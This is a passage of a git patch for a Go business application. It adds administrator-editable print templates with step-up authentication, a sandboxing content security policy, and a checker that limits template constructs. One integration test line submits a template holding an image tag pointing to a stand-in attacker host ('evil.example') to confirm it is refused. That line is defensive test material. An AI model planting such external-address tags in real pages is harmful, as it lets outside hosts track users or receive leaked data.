++	Version   int        `json:"version"`
++	UpdatedBy *string    `json:"updatedBy"`
++	UpdatedAt *time.Time `json:"updatedAt"`
++}
++
++// PrintTemplateListResponse lists every registered print form.
++type PrintTemplateListResponse struct {
++	Items []PrintTemplateForm `json:"items"`
++}
++
++// PrintTemplateResponse is a form and the text to edit: the tenant's
++// template, or the built-in page written as one.
++type PrintTemplateResponse struct {
++	Form PrintTemplateForm `json:"form"`
++	Body string            `json:"body"`
++}
++
++// SavePrintTemplateRequest stores a template in place of version (0: none yet).
++type SavePrintTemplateRequest struct {
++	Body    string `json:"body" binding:"required"`
++	Version int    `json:"version" binding:"min=0"`
++}
++
++// ResetPrintTemplateRequest removes the template of version.
++type ResetPrintTemplateRequest struct {
++	Version int `json:"version" binding:"min=1"`
++}
++
++// PreviewPrintTemplateRequest runs a template on a document, or on a sample
++// form without documentId.
++type PreviewPrintTemplateRequest struct {
++	Body       string  `json:"body" binding:"required"`
++	DocumentID *string `json:"documentId"`
++}
++
++// PreviewPrintTemplateResponse is the whole printed page.
++type PreviewPrintTemplateResponse struct {
++	HTML string `json:"html"`
++}
+diff --git a/internal/infrastructure/http/v1/handlers/print.go b/internal/infrastructure/http/v1/handlers/print.go
+index 0aca9597..4dfab4f1 100644
+--- a/internal/infrastructure/http/v1/handlers/print.go
++++ b/internal/infrastructure/http/v1/handlers/print.go
+@@ -57,7 +57,22 @@ func NewDocumentPrintHandler[T any](
+ 	base *BaseHandler,
+ 	cfg DocumentPrintHandlerConfig[T],
+ ) *DocumentPrintHandler[T] {
+-	return &DocumentPrintHandler[T]{BaseHandler: base, cfg: cfg}
++	h := &DocumentPrintHandler[T]{BaseHandler: base, cfg: cfg}
++	if cfg.Registry != nil {
++		cfg.Registry.SetSource(cfg.DocType, h.printData)
++	}
++	return h
++}
++
++// printData reads the document as its reader may and fills the form: RLS in
++// GetByID, FLS by the read projection, as GET /:id.
++func (h *DocumentPrintHandler[T]) printData(ctx context.Context, docID id.ID) (*printing.PrintData, error) {
++	doc, err := h.cfg.Service.GetByID(ctx, docID)
++	if err != nil {
++		return nil, err
++	}
++	readPolicy := security.GetFieldPolicy(ctx, h.cfg.EntityName, "read")
++	return h.cfg.BuildPrintData(ctx, security.ProjectForRead(doc, readPolicy), readPolicy)
+ }
+ 
+ // Print handles GET /document/{type}/:id/print?format=<name>&output=html|pdf|docx
+@@ -92,16 +107,7 @@ func (h *DocumentPrintHandler[T]) Print(c *gin.Context) {
+ 		return
+ 	}
+ 
+-	// Fetch document — triggers RLS dimension check via BaseDocumentService.
+-	doc, err := h.cfg.Service.GetByID(ctx, docID)
+-	if err != nil {
+-		h.Error(c, err)
+-		return
+-	}
+-
+-	// FLS: the template sees only the read projection, exactly like GET /:id.
+-	readPolicy := security.GetFieldPolicy(ctx, h.cfg.EntityName, "read")
+-	printData, err := h.cfg.BuildPrintData(ctx, security.ProjectForRead(doc, readPolicy), readPolicy)
++	printData, err := h.printData(ctx, docID)
+ 	if err != nil {
+ 		h.Error(c, err)
+ 		return
+@@ -116,8 +122,8 @@ func (h *DocumentPrintHandler[T]) Print(c *gin.Context) {
+ 	case "pdf":
+ 		// Render HTML first (same template as output=html), then convert to PDF.
+ 		var htmlBuf bytes.Buffer
+-		if err := h.cfg.Renderer.Render(&htmlBuf, formDef.Template, printData); err != nil {
+-			h.Error(c, apperror.NewInternal(err))
++		if err := h.cfg.Renderer.RenderForm(ctx, &htmlBuf, h.cfg.DocType, formDef, printData); err != nil {
++			h.Error(c, renderError(err))
+ 			return
+ 		}
+ 		if h.cfg.PDFRenderer == nil {
+@@ -144,17 +150,29 @@ func (h *DocumentPrintHandler[T]) Print(c *gin.Context) {
+ 		c.Header("Content-Disposition", contentDisposition(filename, "docx"))
+ 
+ 	default: // html
+-		if err := h.cfg.Renderer.Render(&buf, formDef.Template, printData); err != nil {
+-			h.Error(c, apperror.NewInternal(err))
++		if err := h.cfg.Renderer.RenderForm(ctx, &buf, h.cfg.DocType, formDef, printData); err != nil {
++			h.Error(c, renderError(err))
+ 			return
+ 		}
+ 		c.Header("Content-Type", "text/html; charset=utf-8")
++		// Opened by itself the page keeps the policy of its own head; sandbox
++		// keeps it off the application's origin.
++		c.Header("Content-Security-Policy", printadapter.PrintCSP+"; sandbox allow-modals")
+ 	}
+ 
+ 	c.Status(http.StatusOK)
+ 	_, _ = c.Writer.Write(buf.Bytes())
+ }
+ 
++// renderError keeps a tenant template's own fault (a validation error that
++// names it) and hides everything else.
++func renderError(err error) error {
++	if app, ok := apperror.AsAppError(err); ok && app.Code == apperror.CodeValidation {
++		return app
++	}
++	return apperror.NewInternal(err)
++}
++
+ // ListPrintForms handles GET /document/{type}/print-forms
+ // Returns []PrintFormSummary with available print forms for the document type.
+ func (h *DocumentPrintHandler[T]) ListPrintForms(c *gin.Context) {
+diff --git a/internal/infrastructure/http/v1/handlers/print_templates.go b/internal/infrastructure/http/v1/handlers/print_templates.go
+new file mode 100644
+index 00000000..38ae151d
+--- /dev/null
++++ b/internal/infrastructure/http/v1/handlers/print_templates.go
+@@ -0,0 +1,117 @@
++package handlers
++
++import (
++	"net/http"
++
++	"github.com/gin-gonic/gin"
++
++	"github.com/alex-bogatiuk/metapus/internal/application/printtemplates"
++	"github.com/alex-bogatiuk/metapus/internal/core/apperror"
++	"github.com/alex-bogatiuk/metapus/internal/core/id"
++	"github.com/alex-bogatiuk/metapus/internal/infrastructure/http/v1/dto"
++)
++
++// PrintTemplatesHandler serves the tenant's templates of print forms under
++// /system/print-templates.
++type PrintTemplatesHandler struct {
++	service *printtemplates.Service
++}
++
++// NewPrintTemplatesHandler creates the handler.
++func NewPrintTemplatesHandler(service *printtemplates.Service) *PrintTemplatesHandler {
++	return &PrintTemplatesHandler{service: service}
++}
++
++// List handles GET /system/print-templates.
++func (h *PrintTemplatesHandler) List(c *gin.Context) {
++	forms, err := h.service.List(c.Request.Context())
++	if err != nil {
++		abortWith(c, err)
++		return
++	}
++	items := make([]dto.PrintTemplateForm, len(forms))
++	for i, f := range forms {
++		items[i] = printTemplateForm(f)
++	}
++	c.JSON(http.StatusOK, dto.PrintTemplateListResponse{Items: items})
++}
++
++// Get handles GET /system/print-templates/:entityKey/:formName.
++func (h *PrintTemplatesHandler) Get(c *gin.Context) {
++	form, body, err := h.service.Get(c.Request.Context(), c.Param("entityKey"), c.Param("formName"))
++	if err != nil {
++		abortWith(c, err)
++		return
++	}
++	c.JSON(http.StatusOK, dto.PrintTemplateResponse{Form: printTemplateForm(form), Body: body})
++}
++
++// Save handles PUT /system/print-templates/:entityKey/:formName.
++func (h *PrintTemplatesHandler) Save(c *gin.Context) {
++	var req dto.SavePrintTemplateRequest
++	if err := c.ShouldBindJSON(&req); err != nil {
++		abortWith(c, apperror.NewInvalidRequest(err))
++		return
++	}
++	ctx := c.Request.Context()
++	if _, err := h.service.Save(ctx, c.Param("entityKey"), c.Param("formName"), req.Body, req.Version, c.ClientIP()); err != nil {
++		abortWith(c, err)
++		return
++	}
++	h.Get(c)
++}
++
++// Reset handles POST /system/print-templates/:entityKey/:formName/reset.
++func (h *PrintTemplatesHandler) Reset(c *gin.Context) {
++	var req dto.ResetPrintTemplateRequest
++	if err := c.ShouldBindJSON(&req); err != nil {
++		abortWith(c, apperror.NewInvalidRequest(err))
++		return
++	}
++	if err := h.service.Reset(c.Request.Context(), c.Param("entityKey"), c.Param("formName"), req.Version, c.ClientIP()); err != nil {
++		abortWith(c, err)
++		return
++	}
++	h.Get(c)
++}
++
++// Preview handles POST /system/print-templates/:entityKey/:formName/preview.
++func (h *PrintTemplatesHandler) Preview(c *gin.Context) {
++	var req dto.PreviewPrintTemplateRequest
++	if err := c.ShouldBindJSON(&req); err != nil {
++		abortWith(c, apperror.NewInvalidRequest(err))
++		return
++	}
++	var documentID *id.ID
++	if req.DocumentID != nil && *req.DocumentID != "" {
++		parsed, err := id.Parse(*req.DocumentID)
++		if err != nil {
++			abortWith(c, apperror.NewValidation("Неверный идентификатор документа"))
++			return
++		}
++		documentID = &parsed
++	}
++	page, err := h.service.Preview(c.Request.Context(), c.Param("entityKey"), c.Param("formName"), req.Body, documentID)
++	if err != nil {
++		abortWith(c, err)
++		return
++	}
++	c.JSON(http.StatusOK, dto.PreviewPrintTemplateResponse{HTML: string(page)})
++}
++
++func printTemplateForm(f printtemplates.Form) dto.PrintTemplateForm {
++	out := dto.PrintTemplateForm{
++		EntityKey: f.EntityKey, EntityLabel: f.EntityLabel, FormName: f.Name, Label: f.Label, PaperSize: f.PaperSize,
++		Customized: f.Customized, Version: f.Version, UpdatedAt: f.UpdatedAt,
++	}
++	if f.UpdatedBy != nil {
++		s := f.UpdatedBy.String()
++		out.UpdatedBy = &s
++	}
++	return out
++}
++
++func abortWith(c *gin.Context, err error) {
++	_ = c.Error(err)
++	c.Abort()
++}
+diff --git a/internal/infrastructure/http/v1/print_templates_integration_test.go b/internal/infrastructure/http/v1/print_templates_integration_test.go
+new file mode 100644
+index 00000000..596177ab
+--- /dev/null
++++ b/internal/infrastructure/http/v1/print_templates_integration_test.go
+@@ -0,0 +1,157 @@
++//go:build integration
++
++package v1
++
++import (
++	"context"
++	"net/http"
++	"net/http/httptest"
++	"strings"
++	"testing"
++
++	"github.com/stretchr/testify/require"
++
++	"github.com/alex-bogatiuk/metapus/internal/core/entity"
++	"github.com/alex-bogatiuk/metapus/internal/core/id"
++	"github.com/alex-bogatiuk/metapus/internal/core/json"
++	"github.com/alex-bogatiuk/metapus/internal/core/security"
++	"github.com/alex-bogatiuk/metapus/internal/domain/printing"
++	"github.com/alex-bogatiuk/metapus/internal/infrastructure/http/v1/dto"
++	"github.com/alex-bogatiuk/metapus/internal/infrastructure/http/v1/middleware"
++	printadapter "github.com/alex-bogatiuk/metapus/internal/infrastructure/printing"
++	"github.com/alex-bogatiuk/metapus/internal/metadata"
++)
++
++type printedNote struct {
++	entity.Document
++	Note string `db:"note" json:"note" meta:"label:Примечание"`
++}
++
++func (printedNote) EntityDefinition() entity.Definition {
++	return entity.Definition{Kind: entity.DocumentKind, Key: "printed_note", Name: "PrintedNote", Table: "doc_printed_notes", Route: "printed-notes"}
++}
++func (*printedNote) GetDocumentType() string { return "PrintedNote" }
++
++var printedNoteForm = printing.PrintFormDef{Name: "standard", Label: "Записка", Template: printing.TableTemplate, PaperSize: "A4", Category: printing.CategoryStandard}
++
++func buildPrintedNote(_ context.Context, doc *printedNote, policy *security.FieldPolicy) (*printing.PrintData, error) {
++	note := doc.Note
++	if policy != nil && !policy.IsFieldAllowed("note") {
++		note = "скрыто"
++	}
++	return &printing.PrintData{Table: &printing.PrintTable{Title: "Записка", Subtitle: "№ " + doc.Number,
++		Columns: []string{"Примечание"}, Rows: []printing.PrintTableRow{{Values: []string{note}}}}}, nil
++}
++
++// A tenant's template replaces one form's page for that tenant only, is saved
++// in place of the version it was read at, with its record in the event log in
++// the same transaction, and a reset brings the built-in page back.
++func TestPrintTemplatesPerTenant(t *testing.T) {
++	f := newWebhookFixture(t, 0)
++	f.cfg.Registry.RegisterDocument(Document[printedNote](metadata.Presentation{Singular: "Записка", Plural: "Записки"}).Print(buildPrintedNote, printedNoteForm))
++	f.stepUp.fresh = true
++	stepUp := &diagnosticsStepUp{action: "system.print_templates.write", fresh: true}
++	f.cfg.MFARepo = stepUp
++	docs := make([]id.ID, 2)
++	for i, db := range f.dbs {
++		_, err := db.Pool.Exec(t.Context(), `CREATE TABLE doc_printed_notes(id uuid PRIMARY KEY,number text UNIQUE,date timestamptz,posted bool DEFAULT false,posted_version int DEFAULT 0,description text DEFAULT '',note text,
++			created_by uuid,updated_by uuid,created_at timestamptz,updated_at timestamptz,deletion_mark bool DEFAULT false,version int DEFAULT 1,attributes jsonb,_txid bigint default 0,_deleted_at timestamptz)`)
++		require.NoError(t, err)
++		docs[i] = id.New()
++		_, err = db.Pool.Exec(t.Context(), `INSERT INTO doc_printed_notes(id, number, date, note, created_at, updated_at) VALUES ($1, $2, now(), $3, now(), now())`,
++			docs[i], "N-1", []string{"первая", "вторая"}[i])
++		require.NoError(t, err)
++	}
++	router := NewRouter(f.cfg)
++	call := func(tenantIdx int, method, path, body string) *httptest.ResponseRecorder {
++		t.Helper()
++		req := httptest.NewRequest(method, "/api/v1"+path, strings.NewReader(body))
++		req.Header.Set("Authorization", "Bearer admin-session")
++		req.Header.Set("Content-Type", "application/json")
++		req.Header.Set(middleware.TenantHeader, f.dbs[tenantIdx].ID.String())
++		w := httptest.NewRecorder()
++		router.ServeHTTP(w, req)
++		return w
++	}
++	print := func(tenantIdx int) string {
++		t.Helper()
++		w := call(tenantIdx, http.MethodGet, "/document/printed-notes/"+docs[tenantIdx].String()+"/print", "")
++		require.Equal(t, http.StatusOK, w.Code, w.Body.String())
++		require.Contains(t, w.Header().Get("Content-Security-Policy"), "default-src 'none'")
++		return w.Body.String()
++	}
++	events := func(tenantIdx int) int {
++		var n int
++		require.NoError(t, f.dbs[tenantIdx].Pool.QueryRow(t.Context(), `SELECT count(*) FROM sys_event_log WHERE event_type = 'system.print_template_changed'`).Scan(&n))
++		return n
++	}
++
++	require.Contains(t, print(0), "lines-table", "the built-in page before any template")
++
++	w := call(0, http.MethodGet, "/system/print-templates", "")
++	require.Equal(t, http.StatusOK, w.Code, w.Body.String())
++	var list dto.PrintTemplateListResponse
++	require.NoError(t, json.Unmarshal(w.Body.Bytes(), &list))
++	require.Equal(t, []dto.PrintTemplateForm{{EntityKey: "printed_note", EntityLabel: "Записка", FormName: "standard", Label: "Записка", PaperSize: "A4"}}, list.Items)
++
++	w = call(0, http.MethodGet, "/system/print-templates/printed_note/standard", "")
++	require.Equal(t, http.StatusOK, w.Code, w.Body.String())
++	var got dto.PrintTemplateResponse
++	require.NoError(t, json.Unmarshal(w.Body.Bytes(), &got))
++	require.Equal(t, printadapter.DefaultCustomBody, got.Body, "without a template the built-in page is offered as one")
++
++	own := `{"body":"<p class=\"own\">{{with .Table}}{{range .Rows}}{{range .Values}}{{.}}{{end}}{{end}}{{end}}</p>","version":0}`
++	stepUp.fresh = false
++	require.Equal(t, http.StatusForbidden, call(0, http.MethodPut, "/system/print-templates/printed_note/standard", own).Code, "a change asks to confirm the sign-in")
++	stepUp.fresh = true
++
++	w = call(0, http.MethodPut, "/system/print-templates/printed_note/standard", `{"body":"<img src=\"https://evil.example/p\">","version":0}`)
++	require.Equal(t, http.StatusBadRequest, w.Code, w.Body.String())
++	require.Contains(t, w.Body.String(), "внешние адреса запрещены")
++	require.Zero(t, events(0), "a refused template leaves no record")
++
++	w = call(0, http.MethodPut, "/system/print-templates/printed_note/standard", own)
++	require.Equal(t, http.StatusOK, w.Code, w.Body.String())
++	require.NoError(t, json.Unmarshal(w.Body.Bytes(), &got))
++	require.True(t, got.Form.Customized)
++	require.Equal(t, 1, got.Form.Version)
++	require.NotNil(t, got.Form.UpdatedBy)
++	require.Equal(t, 1, events(0))
++
++	page := print(0)
++	require.Contains(t, page, `<p class="own">первая</p>`)
++	require.Less(t, strings.Index(page, `<meta http-equiv="Content-Security-Policy" content="`+printadapter.PrintCSP+`">`), strings.Index(page, `<p class="own">`),
++		"the policy is inside the page as well, for srcdoc, ahead of the template's output")
++	require.NotEqual(t, -1, strings.Index(page, `http-equiv="Content-Security-Policy"`))
++	require.Contains(t, print(1), "lines-table", "the other tenant keeps the built-in page")
++
++	w = call(0, http.MethodPut, "/system/print-templates/printed_note/standard", own)
++	require.Equal(t, http.StatusConflict, w.Code, "a save over a version read before the last save: %s", w.Body.String())
++	w = call(0, http.MethodPut, "/system/print-templates/printed_note/standard", strings.Replace(own, `"version":0`, `"version":1`, 1))
++	require.Equal(t, http.StatusOK, w.Code, w.Body.String())
++	require.NoError(t, json.Unmarshal(w.Body.Bytes(), &got))
++	require.Equal(t, 2, got.Form.Version)
++	w = call(0, http.MethodPut, "/system/print-templates/printed_note/standard", strings.Replace(own, `"version":0`, `"version":1`, 1))
++	require.Equal(t, http.StatusConflict, w.Code, "a change over a version someone has already changed: %s", w.Body.String())
++	require.Equal(t, 2, events(0), "a refused change leaves no record")
++
++	w = call(0, http.MethodPost, "/system/print-templates/printed_note/standard/preview",
++		`{"body":"<b>{{.FormLabel}}: {{with .Table}}{{range .Rows}}{{range .Values}}{{.}}{{end}}{{end}}{{end}}</b>","documentId":"`+docs[0].String()+`"}`)
++	require.Equal(t, http.StatusOK, w.Code, w.Body.String())
++	var preview dto.PreviewPrintTemplateResponse
++	require.NoError(t, json.Unmarshal(w.Body.Bytes(), &preview))
++	require.Contains(t, preview.HTML, "<b>Записка: первая</b>", "a preview on a real document")
++	w = call(0, http.MethodPost, "/system/print-templates/printed_note/standard/preview", `{"body":"<b>{{.FormLabel}}</b>"}`)
++	require.Equal(t, http.StatusOK, w.Code, w.Body.String())
++	require.Contains(t, w.Body.String(), "Записка")
++
++	w = call(0, http.MethodPost, "/system/print-templates/printed_note/standard/reset", `{"version":2}`)
++	require.Equal(t, http.StatusOK, w.Code, w.Body.String())
++	require.NoError(t, json.Unmarshal(w.Body.Bytes(), &got))
++	require.False(t, got.Form.Customized)
++	require.Equal(t, 3, events(0))
++	require.Contains(t, print(0), "lines-table", "the reset brings the built-in page back")
++	require.Equal(t, http.StatusConflict, call(0, http.MethodPost, "/system/print-templates/printed_note/standard/reset", `{"version":2}`).Code)
++
++	require.Equal(t, http.StatusNotFound, call(0, http.MethodGet, "/system/print-templates/printed_note/other", "").Code)
++}
+diff --git a/internal/infrastructure/http/v1/router.go b/internal/infrastructure/http/v1/router.go
+index 1aa7f64b..dd087715 100644
+--- a/internal/infrastructure/http/v1/router.go
++++ b/internal/infrastructure/http/v1/router.go
+@@ -208,7 +208,7 @@ func NewRouter(cfg RouterConfig) *gin.Engine {
+ 
+ 		// Register entity routes (also populates metadata registry)
+ 		registerCatalogRoutes(protected, cfg, factoryReg, reg, eventLogRepo)
+-		registerDocumentRoutes(protected, cfg, factoryReg, reg, eventLogRepo)
++		prints := registerDocumentRoutes(protected, cfg, factoryReg, reg, eventLogRepo)
+ 		registerRegisterRoutes(protected, cfg, factoryReg, reg)
+ 		RegisterInformationImportRoutes(protected, factoryReg, reg)
+ 		RegisterProcessingRoutes(protected, factoryReg, cfg.MFARepo, eventLogRepo)
+@@ -232,6 +232,7 @@ func NewRouter(cfg RouterConfig) *gin.Engine {
+ 		sysGroup := protected.Group("/system")
+ 		sysGroup.Use(middleware.RequirePermissionOrSystemAdmin(auth.PermissionSystemAdmin))
+ 		registerSystemRoutes(protected, sysGroup, wsGroup, cfg, eventLogRepo, reg, cfg.WSTicketStore, reportCompiler, factoryReg, inFlight)
++		registerPrintTemplateRoutes(sysGroup, cfg, prints, eventLogRepo)
+ 		moduleContext = RouteContext{Root: router, API: v1, Protected: protected, System: sysGroup, Config: cfg, Metadata: reg,
+ 			authenticated: authenticated, protected: protectedChain}
+ 
+diff --git a/internal/infrastructure/http/v1/routes_documents.go b/internal/infrastructure/http/v1/routes_documents.go
+index bd436038..1cec227b 100644
+--- a/internal/infrastructure/http/v1/routes_documents.go
++++ b/internal/infrastructure/http/v1/routes_documents.go
+@@ -23,7 +23,15 @@ import (
+ // registerDocumentRoutes registers document endpoints via the Abstract Factory registry.
+ // Each document type is wired by its DocumentRegistration (see document_factory.go).
+ // Also populates the metadata registry.
+-func registerDocumentRoutes(rg *gin.RouterGroup, cfg RouterConfig, factoryReg *FactoryRegistry, reg *metadata.Registry, eventWriter eventlog.Writer) {
++// documentPrinting is what the print template administration needs from the
++// document routes: the forms, the renderer and the names of document types.
++type documentPrinting struct {
++	forms    *printing.PrintFormRegistry
++	renderer *printadapter.Renderer
++	labels   map[string]string
++}
++
++func registerDocumentRoutes(rg *gin.RouterGroup, cfg RouterConfig, factoryReg *FactoryRegistry, reg *metadata.Registry, eventWriter eventlog.Writer) documentPrinting {
+ 	docsGroup := rg.Group("/document")
+ 
+ 	// Use injected PostingEngine or create default
+@@ -52,7 +60,10 @@ func registerDocumentRoutes(rg *gin.RouterGroup, cfg RouterConfig, factoryReg *F
+ 	printRenderer, printErr := printadapter.NewRenderer()
+ 	if printErr != nil {
+ 		cfg.Logger.Errorw("failed to load print templates", "error", printErr)
++	} else {
++		printRenderer.WithOverrides(postgres.PrintTemplateRepo{})
+ 	}
++	labels := map[string]string{}
+ 
+ 	deps := DocumentDeps{
+ 		BaseHandler:      handlers.NewBaseHandler(),
+@@ -93,6 +104,9 @@ func registerDocumentRoutes(rg *gin.RouterGroup, cfg RouterConfig, factoryReg *F
+ 		caps := documentCapabilitiesForStandardRegistration(factory, handler)
+ 		RegisterDocumentRoutes(docsGroup.Group("/"+factory.RoutePrefix()), handler, factory.Permission(), caps)
+ 		registerDocumentMetadata(factory, factoryReg, reg, refEndpoints, caps)
++		if def, ok := reg.Get(factory.EntityName()); ok {
++			labels[factory.EntityDefinition().Key] = def.Presentation.Singular
++		}
+ 		if basedOn := factoryReg.basedOnMetadata(factory.EntityDefinition().Key); len(basedOn) > 0 {
+ 			if def, ok := reg.Get(factory.EntityName()); ok {
+ 				def.CreateBasedOn = basedOn
+@@ -105,7 +119,11 @@ func registerDocumentRoutes(rg *gin.RouterGroup, cfg RouterConfig, factoryReg *F
+ 		factory.RegisterRoutes(docsGroup.Group("/"+factory.RoutePrefix()), deps)
+ 		caps := documentCapabilitiesForCustomRegistration(factory)
+ 		registerDocumentMetadata(factory, factoryReg, reg, refEndpoints, caps)
++		if def, ok := reg.Get(factory.EntityName()); ok {
++			labels[factory.EntityDefinition().Key] = def.Presentation.Singular
++		}
+ 	}
++	return documentPrinting{forms: printRegistry, renderer: printRenderer, labels: labels}
+ }
+ 
+ type documentMetadataRegistration interface {
+diff --git a/internal/infrastructure/http/v1/routes_print_templates.go b/internal/infrastructure/http/v1/routes_print_templates.go
+new file mode 100644
+index 00000000..e449bc9e
+--- /dev/null
++++ b/internal/infrastructure/http/v1/routes_print_templates.go
+@@ -0,0 +1,39 @@
++package v1
++
++import (
++	"github.com/gin-gonic/gin"
++
++	"github.com/alex-bogatiuk/metapus/internal/application/printtemplates"
++	"github.com/alex-bogatiuk/metapus/internal/core/tenant"
++	"github.com/alex-bogatiuk/metapus/internal/domain/eventlog"
++	"github.com/alex-bogatiuk/metapus/internal/infrastructure/http/v1/handlers"
++	"github.com/alex-bogatiuk/metapus/internal/infrastructure/http/v1/middleware"
++	printadapter "github.com/alex-bogatiuk/metapus/internal/infrastructure/printing"
++	"github.com/alex-bogatiuk/metapus/internal/infrastructure/storage/postgres"
++)
++
++// registerPrintTemplateRoutes mounts the tenant's print templates under
++// /system/print-templates. Only the system administrator edits them, and a
++// change of what every document prints asks to confirm the sign-in.
++func registerPrintTemplateRoutes(sysGroup *gin.RouterGroup, cfg RouterConfig, prints documentPrinting, events eventlog.Writer) {
++	if prints.renderer == nil {
++		return
++	}
++	labels := func(key string) string {
++		if label := prints.labels[key]; label != "" {
++			return label
++		}
++		return key
++	}
++	service := printtemplates.New(prints.forms, postgres.PrintTemplateRepo{}, tenant.ContextTxManager{}, events, prints.renderer, labels, printadapter.DefaultCustomBody)
++	h := handlers.NewPrintTemplatesHandler(service)
++	stepUp := func(action string) gin.HandlerFunc {
++		return middleware.SensitiveActionGuard(cfg.MFARepo, action, cfg.EventLogRepo)
++	}
++	group := sysGroup.Group("/print-templates", middleware.RequireSystemAdmin())
++	group.GET("", h.List)
++	group.GET("/:entityKey/:formName", h.Get)
++	group.PUT("/:entityKey/:formName", stepUp("system.print_templates.write"), h.Save)
++	group.POST("/:entityKey/:formName/reset", stepUp("system.print_templates.write"), h.Reset)
++	group.POST("/:entityKey/:formName/preview", h.Preview)
++}
+diff --git a/internal/infrastructure/printing/custom.go b/internal/infrastructure/printing/custom.go
+new file mode 100644
+index 00000000..456ea8af
+--- /dev/null
++++ b/internal/infrastructure/printing/custom.go
+@@ -0,0 +1,348 @@
++package printing
++
++import (
++	"bytes"
++	"context"
++	"crypto/sha256"
++	"errors"
++	"fmt"
++	"html/template"
++	"io"
++	"regexp"
++	"strings"
++	"sync"
++	"text/template/parse"
++
++	"github.com/alex-bogatiuk/metapus/internal/core/apperror"
++	printmodel "github.com/alex-bogatiuk/metapus/internal/domain/printing"
++)
++
++// A tenant's print template is written by its administrator and filled with
++// the data of whoever prints. html/template escapes that data, but it trusts
++// the author: what the author writes is shown as written, and a template is a
++// program. So a custom template is held to what a print form needs:
++//
++//   - it is the body of the page; the platform writes the head, whose content
++//     security policy comes before anything of the template and so holds in a
++//     srcdoc frame, where the policy of the response does not reach;
++//   - its output may contain only the tags and attributes of a printed
++//     document, without addresses: no links, frames, scripts or forms, images
++//     only inline, styles without imports and external addresses;
++//   - it runs in bounded work: no templates of its own (so no recursion), no
++//     formatting functions such as printf, a range only over a field of the
++//     value at hand, so nested ranges walk the data once, and at most
++//     maxCustomRanges of them; its output stops at MaxCustomOutputBytes.
++const (
++	// MaxCustomTemplateBytes bounds the text of a custom template.
++	MaxCustomTemplateBytes = 64 << 10
++	// MaxCustomOutputBytes bounds the page a custom template writes; the PDF
++	// service accepts 4 MiB of HTML.
++	MaxCustomOutputBytes = 4 << 20
++	maxCustomRanges      = 32
++	maxCustomCalls       = 4
++	maxCompiledTemplates = 256
++	customTemplateName   = "custom"
++)
++
++// PrintCSP is the content security policy of every printed page: no network,
++// no scripts, no frames and no forms; styles and images only inline.
++const PrintCSP = "default-src 'none'; style-src 'unsafe-inline'; img-src data:; font-src data:; form-action 'none'; base-uri 'none'"
++
++// customFuncs are the only functions a custom template may call. The data is
++// formatted already, so the template compares, counts and numbers rows.
++var customFuncs = template.FuncMap{
++	"add": func(a, b int) int { return a + b },
++}
++
++var customBuiltins = []string{"and", "or", "not", "eq", "ne", "lt", "le", "gt", "ge", "len", "index"}
++
++// basePartials are the platform's templates a custom template may include.
++var basePartials = map[string]bool{"styles": true, "table_form": true}
++
++// customView is what a custom template sees: the form's title and its
++// prepared table, the same content as the built-in form and the DOCX file.
++type customView struct {
++	FormLabel string
++	Table     *printmodel.PrintTable
++}
++
++// DefaultCustomBody is the built-in form written as a custom template, the
++// starting point of an administrator's own.
++const DefaultCustomBody = `{{template "styles"}}
++<div class="page">
++  {{template "table_form" .}}
++</div>
++`
++
++type customTemplate struct {
++	tmpl *template.Template
++}
++
++// CompileCustom checks a custom template's text and builds it. A broken rule
++// is a validation error that names it.
++func CompileCustom(body string) (*customTemplate, error) {
++	if strings.TrimSpace(body) == "" {
++		return nil, apperror.NewValidation("Шаблон пуст")
++	}
++	if len(body) > MaxCustomTemplateBytes {
++		return nil, apperror.NewValidation(fmt.Sprintf("Шаблон больше %d КиБ", MaxCustomTemplateBytes>>10))
++	}
++	if err := checkCustomStructure(body); err != nil {
++		return nil, err
++	}
++	base, err := template.New("base").ParseFS(templateFS, "templates/base.gohtml")
++	if err != nil {
++		return nil, fmt.Errorf("parse base print templates: %w", err)
++	}
++	tmpl, err := base.New(customTemplateName).Funcs(customFuncs).Parse(body)
++	if err != nil {
++		return nil, apperror.NewValidation("Ошибка в шаблоне: " + templateErrorText(err))
++	}
++	return &customTemplate{tmpl: tmpl}, nil
++}
++
++func checkCustomStructure(body string) error {
++	funcs := map[string]any{}
++	for name := range customFuncs {
++		funcs[name] = customFuncs[name]
++	}
++	for _, name := range customBuiltins {
++		funcs[name] = true
++	}
++	trees, err := parse.Parse(customTemplateName, body, "{{", "}}", funcs)
++	if err != nil {
++		return apperror.NewValidation("Ошибка в шаблоне: " + templateErrorText(err))
++	}
++	for name := range trees {
++		if name != customTemplateName {
++			return apperror.NewValidation(fmt.Sprintf("Свои шаблоны внутри шаблона ({{define %q}}, {{block}}) не поддерживаются", name))
++		}
++	}
++	tree := trees[customTemplateName]
++	if tree == nil || tree.Root == nil {
++		return nil
++	}
++	c := &structureCheck{}
++	return c.list(tree.Root, false)
++}
++
++type structureCheck struct {
++	ranges int
++	calls  int
++}
++
++func (c *structureCheck) list(list *parse.ListNode, inRange bool) error {
++	if list == nil {
++		return nil
++	}
++	for _, node := range list.Nodes {
++		if err := c.node(node, inRange); err != nil {
++			return err
++		}
++	}
++	return nil
++}
++
++func (c *structureCheck) node(node parse.Node, inRange bool) error {
++	switch n := node.(type) {
++	case *parse.TextNode, *parse.CommentNode, *parse.BreakNode, *parse.ContinueNode, *parse.ActionNode:
++		return nil
++	case *parse.IfNode:
++		return c.branch(&n.BranchNode, inRange)
++	case *parse.WithNode:
++		if inRange && !dotField(n.Pipe) {
++			return apperror.NewValidation(fmt.Sprintf("Строка %d: внутри {{range}} {{with}} может взять только поле текущего значения, например {{with .Table}}", n.Line))
++		}
++		return c.branch(&n.BranchNode, inRange)
++	case *parse.RangeNode:
++		c.ranges++
++		if c.ranges > maxCustomRanges {
++			return apperror.NewValidation(fmt.Sprintf("В шаблоне больше %d циклов {{range}}", maxCustomRanges))
++		}
++		if !dotField(n.Pipe) {
++			return apperror.NewValidation(fmt.Sprintf("Строка %d: {{range}} перебирает только поле текущего значения, например {{range .Rows}}", n.Line))
++		}
++		return c.branch(&n.BranchNode, true)
++	case *parse.TemplateNode:
++		if !basePartials[n.Name] {
++			return apperror.NewValidation(fmt.Sprintf("Строка %d: можно подключить только шаблоны платформы «styles» и «table_form»", n.Line))
++		}
++		if inRange {
++			return apperror.NewValidation(fmt.Sprintf("Строка %d: шаблоны платформы подключаются вне {{range}}", n.Line))
++		}
++		c.calls++
++		if c.calls > maxCustomCalls {
++			return apperror.NewValidation(fmt.Sprintf("Шаблоны платформы подключаются не больше %d раз", maxCustomCalls))
++		}
++		return nil
++	default:
++		return apperror.NewValidation(fmt.Sprintf("Конструкция %q в шаблоне не поддерживается", node.String()))
++	}
++}
++
++func (c *structureCheck) branch(b *parse.BranchNode, inRange bool) error {
